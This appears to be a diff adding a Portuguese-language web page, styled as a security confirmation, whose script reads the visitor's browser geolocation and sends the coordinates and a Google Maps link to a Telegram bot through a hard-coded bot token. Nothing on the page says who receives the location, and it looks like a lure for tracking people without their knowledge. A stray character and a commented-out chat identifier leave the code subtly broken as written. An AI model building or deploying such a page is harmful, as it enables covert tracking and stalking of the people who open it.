@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Confirmação de Localização</title>
+</head>
+
+<body style="text-align:center;margin-top:60px;font-family:Arial;background:#f4f4f4;">
+
+<h2>🔒 Confirmação de Localização</h2>
+<p>Ao clicar no botão abaixo, você autoriza o compartilhamento da sua localização.</p>
+
+<button onclick="getLocation()" 
+style="padding:15px 30px;font-size:16px;background:#0088cc;color:white;border:none;border-radius:8px;cursor:pointer;">
+Compartilhar Localização
+</button>
+v
+<script>
+function getLocation() {
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(sendToTelegram, showError);
+  } else {
+    alert("Geolocalização não suportada pelo navegador.");
+  }
+}
+
+function sendToTelegram(position) {
+
+  const token = "8719190455:AAFqKRdoQIKVp9eN0XRGzw4UVtINE-pSQMw"; //   const chat_id = "1357485339";
+
+  const latitude = position.coords.latitude;
+  const longitude = position.coords.longitude;
+
+  const message = `📍 Nova Localização:
+
+Latitude: ${latitude}
+Longitude: ${longitude}
+
+Mapa:
+https://www.google.com/maps?q=${latitude},${longitude}`;
+
+  fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify({
+      chat_id: chat_id,
+      text: message
+    })
+  })
+  .then(response => alert("Localização enviada com sucesso!"))
+  .catch(error => alert("Erro ao enviar localização."));
+}
+
+function showError(error) {
+  alert("Permissão de localização negada.");
+}
+</script>
+
+</body>
+</html>
